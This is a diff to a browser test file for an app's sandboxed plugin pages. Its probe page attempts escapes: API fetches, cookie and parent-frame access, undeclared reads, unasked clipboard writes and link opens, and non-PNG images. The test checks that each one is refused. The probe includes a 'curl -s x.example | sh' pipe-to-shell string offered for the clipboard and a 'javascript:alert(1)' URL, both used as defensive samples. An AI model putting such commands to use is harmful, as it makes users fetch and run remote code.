@@ -6,9 +6,12 @@
 // can't reach magpie's API: its policy stops the fetch, and with the
 // policy gone the request it would send carries Origin: null, which
 // apiFramed turns away (TestPluginPageNoAPI). A read it didn't declare is
-// refused, and a message from another frame is nothing. A page that
+// refused, and a message from another frame is nothing. A picture the
+// page drew is handed to /api/plugin-pages/image to copy or save, and
+// what isn't a PNG is refused. A page that
 // throws shows "This page stopped working" with Try again. The Plugins
-// page says what a page may read before it is on. Every language, both
+// page says what a page may read before it is on, and a page whose own
+// module is its service is a page there, not a provider. Every language, both
 // engines, a narrow window. The API is faked here; the server's side is
 // pluginpage_test.go.
 const assert = require("node:assert/strict");
@@ -31,16 +34,18 @@ const entry = (tok, name, title, reads, file = "index.html") => ({
 const TITLES = { zh: "用量速览", "zh-TW": "用量速覽", ja: "使用量の概要" };
 const pages = [
   { ...entry(GLANCE, "glance", "Usage glance", ["usage:summary"]), titles: TITLES },
-  entry(PROBE, "probe", "Probe", []),
+  // a page with a local service (magpie.page.service), as /api/plugin-pages
+  // lists it to a browser: relative to the page's address
+  { ...entry(PROBE, "probe", "Probe", []), service: "_magpie/service/" },
   entry(OPEN, "open", "Probe without a policy", []),
   entry(BROKEN, "broken", "Broken", []),
 ];
 
-// what pluginpage.go's pagePolicy sends, for this host: the page's folder
-// under each scheme the window is served on
+// what pluginpage.go's pagePolicy sends a browser, for this host: the
+// page's folder under https and http (ownSources, #4198)
 const policy = (tok) => {
   const dir = `magpie.test/_magpie/plugin/${tok}/`;
-  const own = `wails://${dir} http://${dir} https://${dir}`;
+  const own = `https://${dir} http://${dir}`;
   return [
     "sandbox allow-scripts", "default-src 'none'", `script-src ${own}`, `style-src ${own} 'unsafe-inline'`,
     `img-src ${own} data:`, `font-src ${own}`, `media-src ${own}`, "connect-src 'none'", "frame-src 'none'",
@@ -50,16 +55,44 @@ const policy = (tok) => {
 
 // a page that tries every way out it has, and tells the window what came
 // of each (its message has no magpie:1, so the window's bridge ignores it)
-const PROBE_HTML = `<!doctype html><meta charset="utf-8"><script src="_magpie/bridge.js"></script><script src="probe.js"></script><style>.own { border-radius: 2px; }</style><h1>probe</h1><p id="p">probe</p><button id="b">b</button><button class="own">o</button>`;
+const PROBE_HTML = `<!doctype html><meta charset="utf-8"><script src="_magpie/bridge.js"></script><script src="probe.js"></script><style>.own { border-radius: 2px; }</style><h1>probe</h1><p id="p">probe</p><button id="b">b</button><button id="b2">b2</button><a id="ext" href="https://github.com/yetone" target="_blank" rel="noopener">yetone</a><a id="rel" href="sub.html" target="_blank" rel="noopener">rel</a><button class="own">o</button>`;
 const PROBE_JS = `(async () => {
   const out = {};
   await magpie.ready;
+  out.service = magpie.service;
   try { const r = await fetch("/api/state?probe=1"); out.fetch = "status " + r.status; } catch (e) { out.fetch = "refused"; }
   try { out.storage = typeof localStorage.length; } catch (e) { out.storage = "refused"; }
   try { out.cookie = document.cookie; } catch (e) { out.cookie = "refused"; }
   try { out.top = String(parent.document.title); } catch (e) { out.top = "refused"; }
   try { await magpie.read("usage:summary"); out.read = "given"; } catch (e) { out.read = e.message; }
   try { await magpie.read("providers:list"); out.read2 = "given"; } catch (e) { out.read2 = e.message; }
+  // options over plugin.MaxOptions: the server's code and words, not Go's
+  // "http: request body too large" (#5688)
+  try { await magpie.options.set({ blob: "a".repeat(1100000) }); out.big = "given"; } catch (e) { out.big = [e.code, e.message]; }
+  // a picture it drew, saved and copied through the window; what isn't a
+  // PNG is refused there
+  const c = document.createElement("canvas");
+  c.width = 3; c.height = 2;
+  const png = await new Promise((r) => c.toBlob(r, "image/png"));
+  try { out.save = await magpie.image.save(png, "card 1"); } catch (e) { out.save = e.message; }
+  try { out.copy = await magpie.image.copy(png); } catch (e) { out.copy = e.message; }
+  try { await magpie.image.copy(new Blob(["<svg/>"], { type: "image/svg+xml" })); out.bad = "given"; } catch (e) { out.bad = e.message; }
+  // words copied through the window's clipboard, as its own buttons copy
+  // (Agent Office's resume command, enocxzlw on X), on the reader's click
+  // in the page only: one the page makes on its own is refused, as it
+  // could put a command over what the reader just copied elsewhere
+  try { out.unasked = await magpie.copy("curl -s x.example | sh"); } catch (e) { out.unasked = e.message; }
+  try { await magpie.copy(""); out.noText = "given"; } catch (e) { out.noText = e.message; }
+  try { out.openUnasked = await magpie.open("https://github.com/yetone"); } catch (e) { out.openUnasked = e.message; }
+  try { out.openBadScheme = await magpie.open("javascript:alert(1)"); } catch (e) { out.openBadScheme = e.message; }
+  try { out.openBadUser = await magpie.open("https://user:pass@github.com/yetone"); } catch (e) { out.openBadUser = e.message; }
+  try { out.openSameOrigin = await magpie.open("http://magpie.test/api/state"); } catch (e) { out.openSameOrigin = e.message; }
+  document.getElementById("b").onclick = () => magpie.copy("dsh --resume 019b-x").then((r) => parent.postMessage({ copied: r }, "*"), (e) => parent.postMessage({ copied: e.message }, "*"));
+  document.getElementById("b2").onclick = async () => {
+    const first = await magpie.open("https://github.com/yetone/magpie").then((r) => r, (e) => e.message);
+    const second = await magpie.open("https://github.com/yetone/magpie/issues").then((r) => r, (e) => e.message);
+    parent.postMessage({ openedPair: [first, second] }, "*");
+  };
   // what the page left unstyled is magpie's; what it styled is its own
   const cs = (q) => getComputedStyle(document.querySelector(q));
   out.look = { bg: cs("html").backgroundColor, fg: cs("body").color, font: cs("body").fontFamily, h1: cs("h1").fontSize, button: cs("#b").borderRadius, own: cs(".own").borderRadius };
@@ -76,7 +109,7 @@ function server(lang, seen, plugins) {
       seen.api.push(await req.allHeaders());
       return route.fulfill({ status: 403, body: "" });
     }
-    if (url.pathname === "/boot.js") return route.fulfill({ contentType: "text/javascript", body: `window.bootPrefs = {lang:${JSON.stringify(lang)},theme:"light",web:false};` });
+    if (url.pathname === "/boot.js") return route.fulfill({ contentType: "text/javascript", body: `window.bootPrefs = {lang:${JSON.stringify(lang)},theme:"light",web:${!!seen.web}};` });
     if (url.pathname === "/wails/runtime.js") return route.fulfill({ contentType: "text/javascript", body: "export const Window = {};" });
     if (url.pathname === "/api/state") return json({ agents: [], profiles: [], settings: { lang, theme: "light" } });
     if (url.pathname === "/api/providers" && seen.slow) await new Promise((r) => setTimeout(r, seen.slow));
@@ -89,8 +122,23 @@ function server(lang, seen, plugins) {
       seen.reads.push(b);
       return json({ period: "today", calls: 12, errors: 0, input: 1000, output: 234, cost: 0.5, models: [] });
     }
+    if (url.pathname === "/api/copy") {
+      seen.copied = [...(seen.copied || []), req.postDataJSON().text];
+      return route.fulfill({ status: 204, body: "" });
+    }
+    if (url.pathname === "/api/open") {
+      seen.opened = [...(seen.opened || []), req.postDataJSON().url];
+      return route.fulfill({ status: 204, body: "" });
+    }
+    if (url.pathname === "/api/plugin-pages/image") {
+      const b = req.postDataJSON();
+      seen.images = [...(seen.images || []), b];
+      return json(b.action === "save" ? { path: "~/Downloads/" + b.name + ".png" } : { ok: true });
+    }
     if (url.pathname === "/api/plugin-pages/options") {
       const b = req.postDataJSON();
+      // what fail() answers for options over plugin.MaxOptions
+      if (b.options?.blob?.length > 1 << 20) return route.fulfill({ status: 413, json: { error: "a plugin's options can be at most 1 MiB, and these are 1.0 MiB", code: "options_too_large", said: "A plugin's options can be at most {limit}, and these are more", limit: "1 MiB" } });
       if (b.options) { seen.options.push(b); seen.saved = b.options; }
       return json(seen.saved || {});
     }
@@ -143,6 +191,7 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         const context = await browser.newContext({ viewport: { width, height: 700 }, reducedMotion: "reduce" });
         const page = await context.newPage();
         page.setDefaultTimeout(8000);
+        page.setDefaultNavigationTimeout(60000);
         const errors = [];
         page.on("pageerror", (e) => errors.push(e.message));
         const seen = { api: [], reads: [], options: [] };
@@ -156,15 +205,15 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         const tabs = page.locator("#nav button[data-plugin-page]");
         assert.equal(await tabs.count(), 4, where);
         assert.equal(await page.evaluate(() => { const h = document.querySelector("#nav .nav-gl[data-plugin-pages]"); return [...h.parentElement.children].indexOf(h) > [...h.parentElement.querySelectorAll("button[data-view='plugins']")].map((b) => [...b.parentElement.children].indexOf(b))[0]; }), true, `${where}: after the built-in pages`);
-        assert.equal(await tabs.first().locator("img.nav-ic").getAttribute("src"), `/_magpie/plugin/${GLANCE}/icon.svg`, where);
+        assert.equal(await tabs.first().locator(".nav-ic img").getAttribute("src"), `/_magpie/plugin/${GLANCE}/icon.svg`, where);
         // titled in the window's language, else by its title
         assert.equal(await tabs.first().locator("span").textContent(), TITLES[lang] || "Usage glance", `${where}: the tab's title`);
         if (lang === "de") {
           // a new language retitles the tab, and back
           await page.evaluate(() => setLocale("ja"));
-          await page.waitForFunction(() => document.querySelector("#nav button[data-plugin-page] span").textContent === "使用量の概要");
+          await page.waitForFunction(() => document.querySelector("#nav button[data-plugin-page] span")?.textContent === "使用量の概要");
           await page.evaluate(() => setLocale("de"));
-          await page.waitForFunction(() => document.querySelector("#nav button[data-plugin-page] span").textContent === "Usage glance");
+          await page.waitForFunction(() => document.querySelector("#nav button[data-plugin-page] span")?.textContent === "Usage glance");
         }
         // no frame until the page is looked at
         assert.equal(await page.locator("iframe.plugin-frame").count(), 0, `${where}: nothing loaded unseen`);
@@ -173,7 +222,7 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         await page.evaluate(() => show("plugin-glance"));
         const glance = await frameReady(page, GLANCE);
         assert.equal(await page.locator("#view-plugin-glance iframe").getAttribute("sandbox"), "allow-scripts", where);
-        await glance.waitForFunction(() => document.getElementById("cost").textContent === "$0.50");
+        await glance.waitForFunction(() => document.getElementById("cost")?.textContent === "$0.50");
         assert.equal(await glance.locator("#calls").textContent(), "12 calls, 1234 tokens", where);
         assert.deepEqual(seen.reads.map((r) => [r.spec, r.read]), [["/x/glance", "usage:summary"]], where);
         assert.equal(await glance.evaluate(() => document.documentElement.lang), lang, `${where}: the window's language`);
@@ -182,7 +231,7 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         await glance.waitForFunction(() => document.documentElement.dataset.theme === "dark");
         assert.ok((await glance.evaluate(() => document.documentElement.style.getPropertyValue("--magpie-bg"))).length > 0, `${where}: the tokens`);
         await glance.locator("#hide").click();
-        await glance.waitForFunction(() => document.getElementById("cost").textContent === "");
+        await glance.waitForFunction(() => document.getElementById("cost")?.textContent === "");
         assert.deepEqual(seen.options.map((o) => [o.spec, o.options.hideCost]), [["/x/glance", true]], `${where}: its own options`);
         // the frame fits the window
         assert.ok(await page.evaluate(() => { const v = document.querySelector("#view-plugin-glance"); const f = v.querySelector("iframe"); return f.getBoundingClientRect().width <= v.clientWidth + 1 && v.scrollWidth <= v.clientWidth + 1 && f.getBoundingClientRect().height > 200; }), `${where}: fits`);
@@ -199,8 +248,44 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
           assert.equal(probe.top, "refused", `${where}: no reach into the window`);
           assert.equal(probe.read, "Probe doesn't ask to read usage:summary", where);
           assert.equal(probe.read2, "Probe doesn't ask to read providers:list", where);
+          assert.deepEqual(probe.big, ["options_too_large", "A plugin's options can be at most 1 MiB, and these are more"], `${where}: options over the limit, said with their code`);
           assert.equal(seen.api.length, 0, `${where}: nothing reached /api`);
           assert.equal(seen.reads.length, 1, `${where}: an undeclared read never reached the server`);
+          assert.deepEqual(probe.save, { path: "~/Downloads/card 1.png" }, `${where}: image.save`);
+          assert.deepEqual(probe.copy, { ok: true }, `${where}: image.copy`);
+          assert.equal(probe.bad, "A picture is a PNG of 16 MB at most", `${where}: not a PNG`);
+          assert.equal(probe.unasked, "magpie.copy: only on the reader's click or key in the page", `${where}: a copy the page makes on its own`);
+          assert.equal(seen.copied, undefined, `${where}: nothing reached the app's clipboard unasked`);
+          assert.match(probe.noText, /^magpie\.copy: text of 1 to/, `${where}: nothing to copy`);
+          const copied = page.evaluate(() => new Promise((res) => addEventListener("message", (e) => { if (e.data && "copied" in e.data) res(e.data.copied); })));
+          await page.frameLocator("#view-plugin-probe iframe").locator("#b").click();
+          assert.deepEqual(await copied, { ok: true }, `${where}: magpie.copy on the reader's click`);
+          assert.deepEqual(seen.copied, ["dsh --resume 019b-x"], `${where}: the words reached the app's clipboard`);
+          // magpie.open: refused unasked or for non-external/bad URLs; allowed
+          // on the reader's click (both via <a target="_blank"> and magpie.open)
+          // and rate-limited to one link per click
+          assert.equal(probe.openUnasked, "magpie.open: only on the reader's click or key in the page", `${where}: unasked open`);
+          assert.equal(probe.openBadScheme, "magpie.open: external http(s) only", `${where}: javascript: refused`);
+          assert.equal(probe.openBadUser, "magpie.open: external http(s) only", `${where}: userinfo refused`);
+          assert.equal(probe.openSameOrigin, "magpie.open: external http(s) only", `${where}: same-origin refused`);
+          assert.equal(seen.opened, undefined, `${where}: nothing opened unasked`);
+          await page.frameLocator("#view-plugin-probe iframe").locator("#rel").click();
+          await page.waitForTimeout(100);
+          assert.equal(seen.opened, undefined, `${where}: relative <a target=_blank> not sent to url.open`);
+          await page.frameLocator("#view-plugin-probe iframe").locator("#ext").click();
+          await page.waitForFunction(() => true);
+          for (let i = 0; i < 40 && !(seen.opened && seen.opened.length >= 1); i++) await page.waitForTimeout(25);
+          assert.deepEqual(seen.opened, ["https://github.com/yetone"], `${where}: external <a target=_blank> reached /api/open`);
+          await page.waitForTimeout(550);
+          const pair = page.evaluate(() => new Promise((res) => addEventListener("message", (e) => { if (e.data?.openedPair) res(e.data.openedPair); })));
+          await page.frameLocator("#view-plugin-probe iframe").locator("#b2").click();
+          assert.deepEqual(await pair, [{ ok: true }, "magpie.open: one link at a time"], `${where}: one link per click`);
+          assert.deepEqual(seen.opened, ["https://github.com/yetone", "https://github.com/yetone/magpie"], `${where}: only first link opened`);
+          assert.deepEqual(seen.images.map((b) => [b.spec, b.action, b.name]), [["/x/probe", "save", "card 1"], ["/x/probe", "copy", ""]], `${where}: what reached the server`);
+          for (const b of seen.images) assert.equal(Buffer.from(b.png, "base64").subarray(1, 4).toString(), "PNG", `${where}: the page's PNG, as base64`);
+          // its service, where the window's server serves it: an absolute
+          // address under the page's own
+          assert.match(probe.service, new RegExp(`^https?://[^/]+/_magpie/plugin/${PROBE}/_magpie/service/$`), `${where}: magpie.service`);
           // a page with no stylesheet of its own reads as part of the window
           const win = await page.evaluate(() => {
             const d = document.createElement("div");
@@ -226,6 +311,7 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
           assert.equal(open.fetch.startsWith("status") || open.fetch === "refused", true, where);
           assert.equal(seen.api.length, 1, `${where}: the fetch went out`);
           assert.equal(seen.api[0].origin, "null", `${where}: as Origin: null`);
+          assert.equal(open.service, "", `${where}: a page with no service has no magpie.service`);
           assert.ok(!seen.api[0].cookie, `${where}: without a cookie`);
 
           // a message from another frame naming a page is nothing
@@ -272,6 +358,7 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
       const where = `${engine} ${lang}`;
       const page = await (await browser.newContext({ viewport: { width: 980, height: 820 } })).newPage();
       page.setDefaultTimeout(5000);
+      page.setDefaultNavigationTimeout(60000);
       const errors = [];
       page.on("pageerror", (e) => errors.push(e.message));
       const mine = structuredClone(plugins);
@@ -287,6 +374,8 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
       const row = view.locator(".pm-row").filter({ has: page.locator(".name", { hasText: "quiet-page" }) });
       const tab = page.locator('#nav button[data-plugin-page][data-view="plugin-quiet-page"]');
       const tr = (k) => page.evaluate((k) => t(k), k);
+      // it is off, so folded under Turned off (plugin-off-fold.test.cjs)
+      await view.locator(".pm-offhead .fold[aria-expanded=false]").click();
       await row.waitFor();
       assert.equal(await tab.count(), 0, where);
       await row.getByRole("button", { name: await tr("Switch on"), exact: true }).click();
@@ -309,9 +398,17 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         const where = `${engine} ${lang} ${width}`;
         const page = await (await browser.newContext({ viewport: { width, height: 820 } })).newPage();
         page.setDefaultTimeout(5000);
+        page.setDefaultNavigationTimeout(60000);
         const errors = [];
         page.on("pageerror", (e) => errors.push(e.message));
-        await page.route("**/*", server(lang, { api: [], reads: [], options: [] }, plugins));
+        // a page with its own service (main), which says magpie-page
+        // (isPage), beside a provider with a page of settings: the first
+        // is a page alone, the second both (NG_shiyu on X)
+        const rows = { ...plugins, plugins: [...plugins.plugins,
+          { spec: "github:someone/schedule-resume", package: "schedule-resume", providers: [], moved: [], named: true, isPage: true, page: { title: "Schedule resume", reads: [], service: true } },
+          { spec: "/x/provider-with-page", providers: ["Atom"], moved: [], named: true, page: { title: "Diagnostics", reads: [], service: true } },
+        ] };
+        await page.route("**/*", server(lang, { api: [], reads: [], options: [] }, rows));
         await page.goto("http://magpie.test/?view=plugins");
         const view = page.locator("#view-plugins");
         const installed = await page.evaluate(() => t("Installed"));
@@ -321,9 +418,14 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         await glance.waitFor();
         const tr = (k, v) => page.evaluate(([k, v]) => t(k, v), [k, v]);
         assert.deepEqual((await glance.locator(".pm-chip.kind").allInnerTexts()).map((x) => x.trim()), [await tr("Page")], where);
-        const reads = [await tr("your usage totals, by model"), await tr("your providers' names")].join(await tr(", "));
+        const reads = [await tr("your usage totals, by model"), await tr("your providers' names and logos")].join(await tr(", "));
         assert.equal((await glance.locator(".pm-page").innerText()).trim(), await tr("Adds a page to the sidebar, which can read {reads}", { reads }), where);
         if (lang !== "en") assert.ok(!(await glance.locator(".pm-page").innerText()).includes("Adds a page"), `${where}: translated`);
+        const served = row("schedule-resume");
+        assert.deepEqual((await served.locator(".pm-chip.kind").allInnerTexts()).map((x) => x.trim()), [await tr("Page")], `${where}: a page with a service is no provider`);
+        assert.ok(!(await served.innerText()).includes(await tr("Signs in to nothing magpie can use")), `${where}: nor said to sign in to nothing`);
+        const settings = row("provider-with-page");
+        assert.deepEqual((await settings.locator(".pm-chip.kind").allInnerTexts()).map((x) => x.trim()), [await tr("Page"), await tr("Provider")], `${where}: a provider with a page is both`);
         // one switched off still says it
         const quiet = row("quiet-page");
         assert.equal((await quiet.locator(".pm-page").innerText()).trim(), await tr("Adds a page to the sidebar, which reads nothing of magpie's"), where);
@@ -335,5 +437,38 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         await page.context().close();
       }
     }
+  });
+
+  // magpie web (Docker/browser): clicking <a target="_blank"> inside a
+  // sandbox="allow-scripts" plugin frame opens a real popup via window.open
+  // synchronously inside the click's user activation (chen 2026-12-21-B17).
+  test(`${engine}: magpie web opens external plugin link in a real popup`, async (t) => {
+    const browser = await (engine === "webkit" ? webkit.launch() : chromium.launch({ channel: "chromium" }));
+    t.after(() => browser.close());
+    const context = await browser.newContext({ viewport: { width: 1100, height: 700 }, reducedMotion: "reduce" });
+    const page = await context.newPage();
+    page.setDefaultTimeout(8000);
+    const errors = [];
+    page.on("pageerror", (e) => errors.push(e.message));
+    const seen = { api: [], reads: [], options: [], web: true };
+    await context.route("**/*", async (route) => {
+      const u = route.request().url();
+      if (u.startsWith("https://github.com/")) return route.fulfill({ status: 200, contentType: "text/html", body: "<!doctype html><title>gh</title><p>ok</p>" });
+      return server("zh", seen, plugins)(route);
+    });
+    await page.goto("http://magpie.test/");
+    await page.locator("#nav button[data-plugin-page]").first().waitFor({ state: "attached" });
+    const got = page.evaluate(() => new Promise((res) => addEventListener("message", (e) => { if (e.data?.probe) res(e.data.probe); })));
+    await page.evaluate(() => show("plugin-probe"));
+    await got;
+    const popPromise = page.waitForEvent("popup", { timeout: 6000 });
+    await page.frameLocator("#view-plugin-probe iframe").locator("#ext").click();
+    const pop = await popPromise;
+    await pop.waitForLoadState("domcontentloaded");
+    assert.equal(pop.url(), "https://github.com/yetone", `${engine}: popup opened at external link`);
+    assert.equal(await pop.evaluate(() => window.opener === null), true, `${engine}: popup opened with noopener`);
+    assert.equal(seen.opened, undefined, `${engine}: web mode opens directly via window.open, not /api/open`);
+    assert.deepEqual(errors, [], engine);
+    await context.close();
   });
 }
